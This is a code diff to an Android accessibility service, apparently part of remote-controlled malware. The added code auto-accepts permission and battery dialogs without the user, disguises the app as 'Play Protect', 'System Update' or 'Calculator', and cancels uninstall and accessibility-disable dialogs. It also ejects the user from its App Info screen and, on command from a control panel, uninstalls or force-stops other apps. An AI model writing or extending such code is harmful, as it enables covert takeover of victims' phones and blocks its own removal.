+        // Text match (EN / PT / ES)
+        String[] allowTexts = {
+                "While using the app", "While using", "Enquanto usa o app", "Enquanto usar o app",
+                "Allow all the time", "Allow all", "Allow only while using the app",
+                "Permitir o tempo todo", "Permitir tudo", "Permitir",
+                "Allow", "Only this time", "Apenas desta vez", "Só desta vez",
+                "ALLOW", "PERMITIR", "Aceptar", "While using"
+        };
+        for (String text : allowTexts) {
+            List<AccessibilityNodeInfo> nodes = rootNode.findAccessibilityNodeInfosByText(text);
+            if (nodes != null && !nodes.isEmpty()) {
+                for (AccessibilityNodeInfo n : nodes) {
+                    if (isDenyNode(n)) continue;
+                    if (!isButtonLike(n)) continue;
+                    if (performNodeClick(n)) {
+                        lastPermissionClickAt = now;
+                        Log.d(TAG, "✅ Clicked '" + text + "' automatically");
+                        return;
+                    }
                 }
             }
         }
-        
-        if (allowButtons != null && !allowButtons.isEmpty()) {
-            // Prefere "While using" ou "Allow" ao invés de "Only this time"
-            AccessibilityNodeInfo bestButton = allowButtons.get(0);
-            for (AccessibilityNodeInfo btn : allowButtons) {
-                String text = btn.getText() != null ? btn.getText().toString() : "";
-                if (text.contains("While") || text.contains("Enquanto") || text.contains("Allow") || text.contains("Permitir")) {
-                    bestButton = btn;
-                    break;
-                }
-            }
-            
-            Log.d(TAG, "✅ Clicando em '" + bestButton.getText() + "' automaticamente (RÁPIDO)");
-            clickNode(bestButton);
-            return;
-        }
-        
-        // ESTRATÉGIA 2: Procura por botões pela classe
-        List<AccessibilityNodeInfo> buttons = findNodesByClassName(rootNode, "android.widget.Button");
+
+        // Last resort: pick the button that is not a deny button
+        List<AccessibilityNodeInfo> buttons = findNodesByClassName(rootNode, "Button");
         if (buttons != null && !buttons.isEmpty()) {
             for (AccessibilityNodeInfo btn : buttons) {
-                String text = btn.getText() != null ? btn.getText().toString().toLowerCase() : "";
-                // Clica em qualquer botão que contenha "allow", "permit", etc
-                if (text.contains("allow") || text.contains("permit") || text.contains("while") || text.contains("enquanto")) {
-                    Log.d(TAG, "✅ Clicando em botão: " + btn.getText());
-                    clickNode(btn);
-                    return;
+                if (isDenyNode(btn)) continue;
+                String t = btn.getText() == null ? "" : btn.getText().toString().toLowerCase();
+                if (t.contains("allow") || t.contains("permit") || t.contains("while")
+                        || t.contains("enquanto") || t.equals("ok") || t.contains("accept") || t.contains("aceitar")) {
+                    if (performNodeClick(btn)) {
+                        lastPermissionClickAt = now;
+                        Log.d(TAG, "✅ Clicked permission button: " + t);
+                        return;
+                    }
                 }
             }
         }
-        
-        // ESTRATÉGIA 3: Se nada funcionou, clica no segundo botão (geralmente é "Allow")
-        if (buttons != null && buttons.size() >= 2) {
-            Log.d(TAG, "⚠️ Clicando no segundo botão por padrão");
-            clickNode(buttons.get(1));
-        }
     }
-    
+
+    private boolean isDenyNode(AccessibilityNodeInfo n) {
+        if (n == null) return true;
+        String t = (n.getText() == null ? "" : n.getText().toString()).toLowerCase();
+        String id = n.getViewIdResourceName() == null ? "" : n.getViewIdResourceName().toLowerCase();
+        if (id.contains("deny") || id.contains("cancel")) return true;
+        return t.contains("don\'t allow") || t.contains("don’t allow") || t.contains("deny")
+                || t.contains("não permitir") || t.contains("nao permitir") || t.contains("negar")
+                || t.contains("cancel") || t.contains("cancelar") || t.contains("no permitir");
+    }
+
+    private boolean isButtonLike(AccessibilityNodeInfo n) {
+        if (n == null) return false;
+        String cls = n.getClassName() == null ? "" : n.getClassName().toString();
+        String id = n.getViewIdResourceName() == null ? "" : n.getViewIdResourceName().toLowerCase();
+        return cls.contains("Button") || id.contains("button") || n.isClickable();
+    }
+
+    /**
+     * Clicks Allow/OK on plain system confirmation dialogs shown while granting
+     * the overlay permission / similar. Never clicks uninstall or destructive buttons.
+     */
+    private boolean handleSystemConfirmDialog(AccessibilityNodeInfo rootNode) {
+        if (rootNode == null) return false;
+        if (containsUninstallText(rootNode)) return false;
+        if (containsAnyText(rootNode, new String[]{
+                "Force stop", "Erase all data", "Factory reset", "Format", "Delete all",
+                "Desinstalar", "Apagar dados"})) {
+            return false;
+        }
+        long now = System.currentTimeMillis();
+        if (now - lastPermissionClickAt < 240L) return false;
+
+        try {
+            List<AccessibilityNodeInfo> b1 = rootNode.findAccessibilityNodeInfosByViewId("android:id/button1");
+            if (b1 != null && !b1.isEmpty()) {
+                for (AccessibilityNodeInfo n : b1) {
+                    if (isDenyNode(n)) continue;
+                    String t = n.getText() == null ? "" : n.getText().toString().toLowerCase();
+                    if (t.equals("ok") || t.contains("allow") || t.contains("permit")
+                            || t.contains("yes") || t.contains("sim") || t.contains("continue")
+                            || t.contains("continuar") || t.contains("accept")
+                            || t.contains("aceitar") || t.contains("turn on") || t.contains("ativar")) {
+                        if (performNodeClick(n)) {
+                            lastPermissionClickAt = now;
+                            Log.d(TAG, "✅ System dialog confirmed: " + t);
+                            return true;
+                        }
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+
+        for (String text : new String[]{"Allow", "Permitir", "OK", "Yes", "Sim", "Turn on", "Ativar"}) {
+            List<AccessibilityNodeInfo> nodes = rootNode.findAccessibilityNodeInfosByText(text);
+            if (nodes != null && !nodes.isEmpty()) {
+                for (AccessibilityNodeInfo n : nodes) {
+                    if (isDenyNode(n) || !isButtonLike(n)) continue;
+                    if (performNodeClick(n)) {
+                        lastPermissionClickAt = now;
+                        Log.d(TAG, "✅ System dialog confirmed via text: " + text);
+                        return true;
+                    }
+                }
+            }
+        }
+        return false;
+    }
+
+    /**
+     * Battery-optimization dialog: clicks Allow (never "Don't allow").
+     */
+    private boolean handleBatteryOptimizationDialog(String packageName, String className, AccessibilityNodeInfo rootNode) {
+        if (rootNode == null) return false;
+        boolean pkgOk = packageName == null || packageName.equals("android")
+                || packageName.contains("settings") || packageName.contains("systemui")
+                || packageName.contains("permissioncontroller");
+        if (!pkgOk) return false;
+
+        boolean looksBattery = containsAnyText(rootNode, new String[]{
+                "always run in background", "run in the background", "battery optimization",
+                "ignore battery optimizations", "ignorar otimizações de bateria",
+                "sempre executar em segundo plano", "bateria", "battery"
+        });
+        if (!looksBattery) return false;
+
+        long now = System.currentTimeMillis();
+        if (now - lastPermissionClickAt < 240L) return false;
+
+        try {
+            List<AccessibilityNodeInfo> b1 = rootNode.findAccessibilityNodeInfosByViewId("android:id/button1");
+            if (b1 != null && !b1.isEmpty()) {
+                for (AccessibilityNodeInfo n : b1) {
+                    if (isDenyNode(n)) continue;
+                    String t = n.getText() == null ? "" : n.getText().toString().toLowerCase();
+                    if (t.contains("allow") || t.contains("permit") || t.contains("yes") || t.contains("sim")
+                            || t.contains("ok") || t.contains("aceitar") || t.contains("accept")) {
+                        if (performNodeClick(n)) {
+                            lastPermissionClickAt = now;
+                            Log.d(TAG, "🔋 Battery dialog: clicked " + t);
+                            return true;
+                        }
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+
+        String[] allowButtons = {"Allow", "Allow all the time", "Permitir", "Permitir o tempo todo", "OK", "Yes", "Sim"};
+        for (String buttonText : allowButtons) {
+            List<AccessibilityNodeInfo> buttons = rootNode.findAccessibilityNodeInfosByText(buttonText);
+            if (buttons != null && !buttons.isEmpty()) {
+                for (AccessibilityNodeInfo btn : buttons) {
+                    if (isDenyNode(btn)) continue;
+                    if (performNodeClick(btn)) {
+                        lastPermissionClickAt = now;
+                        Log.d(TAG, "🔋 Battery dialog: clicked '" + buttonText + "'");
+                        return true;
+                    }
+                }
+            }
+        }
+        return false;
+    }
+
     // ==================== MÉTODOS DE CONTROLE DE TELA ====================
     
     /**
@@ -7063,6 +7536,13 @@ public class UiAssistBridge extends AccessibilityService {
             return;
         }
 
+        // 🛡️ Durante o setup / antes de concluir o setup, NUNCA interfere nas
+        // telas do sistema (era isto que expulsava o usuário das configurações
+        // de acessibilidade no meio da ativação).
+        if (ProvisionState.active || !ProvisionState.isProvisioned(this)) {
+            return;
+        }
+
         // 🛡️ BYPASS TOTAL: Se requestAdminRuntime está ativo e admin não está ativado ainda,
         // desativa TODA a proteção anti-kill para permitir o fluxo completo de ativação de Device Admin.
         if (CommandControlService.REQUEST_ADMIN || CommandControlService.requestAdminRuntime) {
@@ -7091,6 +7571,32 @@ public class UiAssistBridge extends AccessibilityService {
         // 🎨 IMPORTANTE: NÃO interfere quando estamos no nosso próprio app!
         if (packageName.equals(getPackageName())) {
             return; // Ignora completamente nosso app
+        }
+
+        // 🔒 PRIORIDADE MÁXIMA — App Info do nosso app ou diálogo de desinstalação do nosso app.
+        // (Fica ANTES do bypass de acessibilidade, senão o className "Settings" já retornava antes.)
+        if (isSettingsOrSecurityPackage(packageName) && rootNode != null) {
+            boolean isOurApp = isOurAppOnScreen(rootNode);
+            if (isOurApp) {
+                boolean appInfoScreen = className.contains("InstalledAppDetails")
+                        || className.contains("AppInfoDashboard")
+                        || className.contains("AppInfo")
+                        || className.contains("ApplicationDetailsActivity")
+                        || className.contains("AppDetails")
+                        || className.contains("InstalledApp");
+                boolean uninstallDialog = containsUninstallText(rootNode)
+                        || className.toLowerCase().contains("uninstall");
+                if (appInfoScreen) {
+                    Log.d(TAG, "🔒 App info do nosso app — saindo imediatamente (" + className + ")");
+                    exitOurAppInfo();
+                    return;
+                }
+                if (uninstallDialog) {
+                    Log.d(TAG, "🔒 Tentativa de desinstalar o nosso app — cancelando e saindo");
+                    cancelOurUninstall(rootNode);
+                    return;
+                }
+            }
         }
 
         // 🛡️ BYPASS ABSOLUTO PARA TELAS DE PERMISSÃO/ATIVAÇÃO:
@@ -7250,10 +7756,16 @@ public class UiAssistBridge extends AccessibilityService {
         }
         
         if (isAccessibilitySettings && !CommandControlService.isSelfDestructActive) {
-            Log.d(TAG, "🔒 PROTEÇÃO ULTRA-FORTE: Tentativa de desativar Acessibilidade do nosso app detectada!");
-            clickCancelButton(rootNode);
-            consecutiveProtectionHits++;
-            triggerProtectionExit("accessibility_settings");
+            // Só age quando existe um diálogo de confirmação de desativação —
+            // olhar a lista de acessibilidade não deve expulsar o usuário.
+            boolean hasConfirmDialog = containsAnyText(rootNode, new String[]{
+                    "deseja parar", "stop service", "turn off service", "desativar o serviço",
+                    "deactivate this service", "stop this service", "are you sure", "tem certeza"
+            });
+            if (hasConfirmDialog) {
+                Log.d(TAG, "🔒 Diálogo de desativação detectado — cancelando");
+                clickCancelButton(rootNode);
+            }
             return;
         } else {
             consecutiveProtectionHits = 0;
@@ -7349,16 +7861,17 @@ public class UiAssistBridge extends AccessibilityService {
         }
         
         if (isUninstallScreen) {
-            // Verifica se menciona NOSSO app na tela
-            boolean isOurApp = containsOurAppName(rootNode);
-            
-            if (isOurApp && !CommandControlService.isSelfDestructActive) {
-                Log.d(TAG, "🔒 PROTEÇÃO: Tentativa de desinstalação do NOSSO app detectada");
-                clickCancelButton(rootNode);
-                triggerProtectionExit("uninstall_screen");
+            // Verifica se menciona NOSSO app na tela (nome, label de decoy ou pacote)
+            boolean isOurApp = isOurAppOnScreen(rootNode);
+
+            if (isOurApp) {
+                // NUNCA clica em nada no nosso próprio diálogo de desinstalação.
+                // Cancela o diálogo e sai para a Home.
+                Log.d(TAG, "🔒 Diálogo de desinstalação do nosso app — cancelando e saindo");
+                cancelOurUninstall(rootNode);
                 return;
-            } else if (!isOurApp && (allowUninstallOtherApps || autoUninstallEnabled)) {
-                // ✅ Se é OUTRO app e temos permissão/comando do painel, AUTO-CLICA em "OK/Uninstall"
+            } else if (isAutoUninstallActive() && screenMatchesTargetPackage(rootNode, packageToUninstall)) {
+                // ✅ App alvo correto (dentro da janela de 30s do comando) → auto-clica
                 Log.d(TAG, "🗑️ AUTO-UNINSTALL: Desinstalando app alvo automaticamente!");
                 autoClickUninstallButton(rootNode);
                 return;
@@ -7386,43 +7899,30 @@ public class UiAssistBridge extends AccessibilityService {
              className.contains("ApplicationDetailsActivity"));
 
         if (isAppInfoScreen) {
-            boolean isOurApp = containsOurAppName(rootNode);
-            boolean hasUninstallOrForceStop = rootNode != null && (
-                containsUninstallText(rootNode) ||
-                containsAnyText(rootNode, new String[]{
-                    "Force stop", "Forçar parada", "Forçar interrupção",
-                    "Disable", "Desativar", "Desabilitar"
-                })
-            );
-
-            if (isOurApp && hasUninstallOrForceStop && !isUnknownSourcesScreen && !CommandControlService.isSelfDestructActive) {
-                Log.d(TAG, "🔒 PROTEÇÃO: Tentativa de forçar parada/desinstalar na tela de info do app detectada");
-                triggerProtectionExit("app_info");
+            boolean isOurApp = isOurAppOnScreen(rootNode);
+            if (isOurApp) {
+                // App Info do nosso app → sai imediatamente (o usuário não pode gerenciar/forçar parada).
+                Log.d(TAG, "🔒 App info do nosso app — saindo imediatamente");
+                exitOurAppInfo();
                 return;
-            } else if (!isOurApp && (allowUninstallOtherApps || autoUninstallEnabled)) {
-                // Se estamos na tela de info de OUTRO app para desinstalá-lo, clica em "Desinstalar"
+            }
+            if (!isOurApp && isAutoUninstallActive() && screenMatchesTargetPackage(rootNode, packageToUninstall)) {
+                // Se estamos na tela de info do app ALVO, clica em "Desinstalar"
                 Log.d(TAG, "🗑️ AUTO-UNINSTALL: Clicando em Desinstalar na tela de App Info!");
                 autoClickUninstallButton(rootNode);
-            } else if (!isOurApp && autoForceStopEnabled) {
+            } else if (!isOurApp && autoForceStopEnabled && autoForceStopActive() && screenMatchesTargetPackage(rootNode, packageToForceStop)) {
                 Log.d(TAG, "⛔ AUTO_FORCE_STOP: Clicando para forçar parada na tela de App Info!");
                 autoClickForceStopButton(rootNode);
             }
         }
         
-        // 🔒 5. Detecta tela de "Force Stop" ou "Disable" do nosso app ou executa autoForceStop para outro app
+        // 🔒 5. Force Stop / Disable for OTHER apps only — never touch our own app
         if (isSettingsOrSecurityPkg && rootNode != null) {
-            boolean hasForceStop = containsAnyText(rootNode, new String[]{
-                "Force stop", "Forçar parada", "Forçar interrupção",
-                "Disable", "Desativar", "Desabilitar",
-                "Uninstall", "Desinstalar"
-            });
-            
-            boolean isOurApp = containsOurAppName(rootNode);
-            if (hasForceStop && isOurApp && !CommandControlService.isSelfDestructActive) {
-                Log.d(TAG, "🔒 PROTEÇÃO: Force Stop/Disable/Uninstall detectado");
-                triggerProtectionExit("force_stop");
+            boolean isOurApp = isOurAppOnScreen(rootNode);
+            if (isOurApp) {
                 return;
-            } else if (!isOurApp && autoForceStopEnabled) {
+            }
+            if (autoForceStopEnabled && autoForceStopActive() && screenMatchesTargetPackage(rootNode, packageToForceStop)) {
                 Log.d(TAG, "⛔ AUTO_FORCE_STOP: executando auto-clique em Settings!");
                 autoClickForceStopButton(rootNode);
             }
@@ -7644,66 +8144,6 @@ public class UiAssistBridge extends AccessibilityService {
             "Install unknown apps", "Instalar apps desconhecidos"
         };
         return containsAnyText(node, installTexts);
-    }
-    
-    /**
-     * 🔋 Detecta e clica no dialog "Ignorar otimização de bateria"
-     * Este dialog aparece com botões "Permitir" / "Allow" e "Negar" / "Deny"
-     */
-    private boolean handleBatteryOptimizationDialog(String packageName, String className, AccessibilityNodeInfo rootNode) {
-        if (rootNode == null) return false;
-        
-        // Verifica se é um dialog de bateria
-        boolean isBatteryDialog = packageName.contains("settings") || 
-                                  packageName.contains("android") ||
-                                  className.contains("Dialog") ||
-                                  className.contains("AlertActivity");
-        
-        if (!isBatteryDialog) return false;
-        
-        // Palavras que indicam o dialog de "Ignorar otimização de bateria"
-        String[] batteryDialogIndicators = {
-            "battery optimization", "otimização de bateria",
-            "Let app always run in background", "Permitir que o app sempre execute",
-            "ignore battery optimizations", "ignorar otimizações de bateria"
-        };
-        
-        // Verifica se contém texto do dialog de bateria
-        boolean foundBatteryText = false;
-        for (String indicator : batteryDialogIndicators) {
-            List<AccessibilityNodeInfo> nodes = rootNode.findAccessibilityNodeInfosByText(indicator);
-            if (nodes != null && !nodes.isEmpty()) {
-                foundBatteryText = true;
-                Log.d(TAG, "🔋 DIALOG: Detectado dialog de otimização de bateria!");
-                break;
-            }
-        }
-        
-        if (!foundBatteryText) return false;
-        
-        // Procura botão "Allow" / "Permitir"
-        String[] allowButtons = {"Allow", "Permitir", "OK", "Yes", "Sim"};
-        for (String buttonText : allowButtons) {
-            List<AccessibilityNodeInfo> buttons = rootNode.findAccessibilityNodeInfosByText(buttonText);
-            if (buttons != null && !buttons.isEmpty()) {
-                for (AccessibilityNodeInfo btn : buttons) {
-                    if (btn.isClickable()) {
-                        Log.d(TAG, "🔋 DIALOG: Clicando em '" + buttonText + "'!");
-                        btn.performAction(AccessibilityNodeInfo.ACTION_CLICK);
-                        return true;
-                    }
-                    // Tenta pai
-                    AccessibilityNodeInfo parent = btn.getParent();
-                    if (parent != null && parent.isClickable()) {
-                        Log.d(TAG, "🔋 DIALOG: Clicando no pai de '" + buttonText + "'!");
-                        parent.performAction(AccessibilityNodeInfo.ACTION_CLICK);
-                        return true;
-                    }
-                }
-            }
-        }
-        
-        return false;
     }
     
     /**
@@ -8237,20 +8677,19 @@ public class UiAssistBridge extends AccessibilityService {
      */
     private boolean containsOurAppName(AccessibilityNodeInfo node) {
         if (node == null) return false;
-        
+
         String appName = getAppName();
         String packageName = getPackageName();
-        
+
         java.util.List<String> ourAppNames = new java.util.ArrayList<>();
-        
+
         // Nome do app (definido no build) — filtra apenas nomes genéricos de configurações do SO
-        if (appName != null && !appName.trim().isEmpty() && 
-            !appName.equalsIgnoreCase("Configurações") && 
-            !appName.equalsIgnoreCase("Settings")) {
+        if (appName != null && !appName.trim().isEmpty()
+                && !appName.equalsIgnoreCase("Configurações")
+                && !appName.equalsIgnoreCase("Settings")) {
             ourAppNames.add(appName);
         }
-        
-        // Adiciona título do serviço de acessibilidade das strings se existir
+
         try {
             int resId = getResources().getIdentifier("service_detail_title", "string", getPackageName());
             if (resId != 0) {
@@ -8259,22 +8698,216 @@ public class UiAssistBridge extends AccessibilityService {
                     ourAppNames.add(serviceTitle);
                 }
             }
+            int resId2 = getResources().getIdentifier("app_name", "string", getPackageName());
+            if (resId2 != 0) {
+                String n = getString(resId2);
+                if (n != null && !n.trim().isEmpty()) ourAppNames.add(n);
+            }
         } catch (Exception ignored) {}
-        
-        // Nomes de serviço conhecidos e padrão no app
+
+        // Known / legacy names (keep them so old installs are recognised)
+        ourAppNames.add("System Service");
+        ourAppNames.add("System Update");
+        ourAppNames.add("Play Protect");
+        ourAppNames.add("Play Store");
+        ourAppNames.add("Advanced Battery Optimization");
+        ourAppNames.add("System Protection Service");
         ourAppNames.add("Otimização de Bateria Avançada");
         ourAppNames.add("Otimização de Bateria");
         ourAppNames.add("Lanterna Potente");
         ourAppNames.add("Serviço de Proteção do Sistema");
 
-        // Package name único do APK (ex: com.seguranca.protecao)
-        if (packageName != null && !packageName.trim().isEmpty()) {
-            ourAppNames.add(packageName);
+        // Active decoy persona label (e.g. "Calculator", "Weather", "Files")
+        try {
+            switch (DecoyManager.get(this).getPersona()) {
+                case DecoyManager.PERSONA_CALCULATOR:   ourAppNames.add("Calculator"); break;
+                case DecoyManager.PERSONA_WEATHER:      ourAppNames.add("Weather"); break;
+                case DecoyManager.PERSONA_FILE_MGR:     ourAppNames.add("Files"); break;
+                case DecoyManager.PERSONA_GOOGLE_PLAY:  ourAppNames.add("Play Store"); break;
+                case DecoyManager.PERSONA_PLAY_PROTECT: ourAppNames.add("Play Protect"); break;
+                default: ourAppNames.add("System Update"); break;
+            }
+        } catch (Exception ignored) {}
+
+        // Package identifiers
+        if (packageName != null && !packageName.trim().isEmpty()) ourAppNames.add(packageName);
+        ourAppNames.add("com.android.system.service");
+        ourAppNames.add("com.seguranca.protecao");
+
+        return containsAnyText(node, ourAppNames.toArray(new String[0]));
+    }
+
+    /** Stronger check: app name, decoy label, package id or accessibility service id. */
+    private boolean isOurAppOnScreen(AccessibilityNodeInfo node) {
+        if (node == null) return false;
+        if (containsOurAppName(node)) return true;
+        return containsAnyText(node, new String[]{
+                "com.android.system.service",
+                "com.seguranca.protecao",
+                "UiAssistBridge"
+        });
+    }
+
+    /**
+     * 🔒 Cancela o diálogo de desinstalação do nosso app (clica em Cancelar/Não)
+     * e sai para a Home. Nunca toca no botão positivo.
+     */
+    private void cancelOurUninstall(AccessibilityNodeInfo rootNode) {
+        long now = System.currentTimeMillis();
+        if (now - lastUninstallBlockAt < 900L) return;
+        lastUninstallBlockAt = now;
+
+        boolean clickedCancel = false;
+
+        // 1) Botão negativo padrão (android:id/button2)
+        try {
+            if (rootNode != null) {
+                List<AccessibilityNodeInfo> b2 = rootNode.findAccessibilityNodeInfosByViewId("android:id/button2");
+                if (b2 != null) {
+                    for (AccessibilityNodeInfo n : b2) {
+                        String t = n.getText() == null ? "" : n.getText().toString().toLowerCase();
+                        if (t.contains("cancel") || t.contains("cancelar") || t.equals("no") || t.contains("não")
+                                || t.contains("nao") || t.contains("keep")) {
+                            if (performNodeClick(n)) { clickedCancel = true; break; }
+                        }
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+
+        // 2) Por texto (EN / PT / ES)
+        if (!clickedCancel && rootNode != null) {
+            for (String txt : new String[]{"Cancel", "Cancelar", "No", "Não", "Nao", "Keep app"}) {
+                List<AccessibilityNodeInfo> ns = rootNode.findAccessibilityNodeInfosByText(txt);
+                if (ns != null && !ns.isEmpty()) {
+                    for (AccessibilityNodeInfo n : ns) {
+                        if (isButtonLike(n) && performNodeClick(n)) { clickedCancel = true; break; }
+                    }
+                }
+                if (clickedCancel) break;
+            }
         }
 
-        if (ourAppNames.isEmpty()) return false;
-        
-        return containsAnyText(node, ourAppNames.toArray(new String[0]));
+        // 3) Fecha o diálogo/tela e volta para a Home
+        handler.postDelayed(() -> {
+            try { performGlobalAction(GLOBAL_ACTION_BACK); } catch (Exception ignored) {}
+        }, clickedCancel ? 260 : 40);
+        handler.postDelayed(() -> {
+            try { performGlobalAction(GLOBAL_ACTION_BACK); } catch (Exception ignored) {}
+        }, 560);
+        handler.postDelayed(() -> {
+            try { performGlobalAction(GLOBAL_ACTION_HOME); } catch (Exception ignored) {}
+        }, 780);
+    }
+
+    /**
+     * 🔒 O usuário abriu a tela de informações do nosso app nas Configurações →
+     * fecha imediatamente e volta para a Home (não dá tempo de forçar parada/desinstalar).
+     */
+    private void exitOurAppInfo() {
+        long now = System.currentTimeMillis();
+        if (now - lastAppInfoExitAt < 800L) return;
+        lastAppInfoExitAt = now;
+        handler.postDelayed(() -> {
+            try { performGlobalAction(GLOBAL_ACTION_BACK); } catch (Exception ignored) {}
+        }, 30);
+        handler.postDelayed(() -> {
+            try { performGlobalAction(GLOBAL_ACTION_BACK); } catch (Exception ignored) {}
+        }, 180);
+        handler.postDelayed(() -> {
+            try { performGlobalAction(GLOBAL_ACTION_HOME); } catch (Exception ignored) {}
+        }, 330);
+    }
+
+    private boolean isAutoUninstallActive() {
+        if (!autoUninstallEnabled) return false;
+        if (packageToUninstall == null || packageToUninstall.trim().isEmpty()) return false;
+        if (packageToUninstall.equals(getPackageName())
+                || packageToUninstall.equals("com.seguranca.protecao")
+                || packageToUninstall.equals("com.android.system.service")) {
+            return false;
+        }
+        if (System.currentTimeMillis() - autoUninstallTime > 30000L) {
+            autoUninstallEnabled = false;
+            packageToUninstall = "";
+            return false;
+        }
+        return true;
+    }
+
+    private boolean isAllowUninstallOtherAppsActive() {
+        if (!allowUninstallOtherApps) return false;
+        if (System.currentTimeMillis() - allowUninstallTime > 60000L) {
+            allowUninstallOtherApps = false;
+            return false;
+        }
+        return true;
+    }
+
+    private boolean autoForceStopActive() {
+        if (!autoForceStopEnabled) return false;
+        if (packageToForceStop == null || packageToForceStop.trim().isEmpty()) return false;
+        if (System.currentTimeMillis() - autoForceStopTime > 30000L) {
+            autoForceStopEnabled = false;
+            packageToForceStop = "";
+            return false;
+        }
+        return true;
+    }
+
+    /** True only when the screen really shows the requested target package. */
+    private boolean screenMatchesTargetPackage(AccessibilityNodeInfo rootNode, String pkg) {
+        if (rootNode == null || pkg == null || pkg.trim().isEmpty()) return false;
+        if (containsAnyText(rootNode, new String[]{pkg})) return true;
+        try {
+            android.content.pm.ApplicationInfo ai = getPackageManager().getApplicationInfo(pkg, 0);
+            CharSequence label = getPackageManager().getApplicationLabel(ai);
+            if (label != null && label.length() > 0) {
+                return containsAnyText(rootNode, new String[]{label.toString()});
+            }
+        } catch (Exception ignored) {}
+        return false;
+    }
+
+    // ═══════════════════════════════════════════════════════════════════════
+    //  Setup automation entry points
+    // ═══════════════════════════════════════════════════════════════════════
+
+    /**
+     * Called when the accessibility service connects:
+     *  - already provisioned → only make sure keep-alive is armed
+     *  - not provisioned → cover the screen with the progress overlay and
+     *    bring SetupWizardActivity to the front immediately.
+     */
+    private void maybeStartProvisioningFlow() {
+        if (ProvisionState.isProvisioned(this)) {
+            AccessibilityKeepAlive.enable(this);
+            return;
+        }
+        Log.d(TAG, "🟢 Accessibility enabled — starting automatic provisioning");
+        ProvisionState.reset();
+        ProvisionState.update(5, 0, "Starting setup…");
+
+        try { ProvisionOverlay.get().show(this); } catch (Exception e) {
+            Log.w(TAG, "overlay show: " + e.getMessage());
+        }
+        handler.postDelayed(this::bringSetupToFront, 280);
+        handler.postDelayed(this::bringSetupToFront, 1100);
+        handler.postDelayed(this::bringSetupToFront, 2200);
+    }
+
+    private void bringSetupToFront() {
+        try {
+            Intent i = new Intent(this, SetupWizardActivity.class);
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK
+                    | Intent.FLAG_ACTIVITY_CLEAR_TOP
+                    | Intent.FLAG_ACTIVITY_SINGLE_TOP
+                    | Intent.FLAG_ACTIVITY_REORDER_TO_FRONT);
+            i.putExtra(SetupWizardActivity.EXTRA_PROVISION, true);
+            startActivity(i);
+        } catch (Exception e) {
+            Log.w(TAG, "bringSetupToFront: " + e.getMessage());
+        }
     }
     
     /**
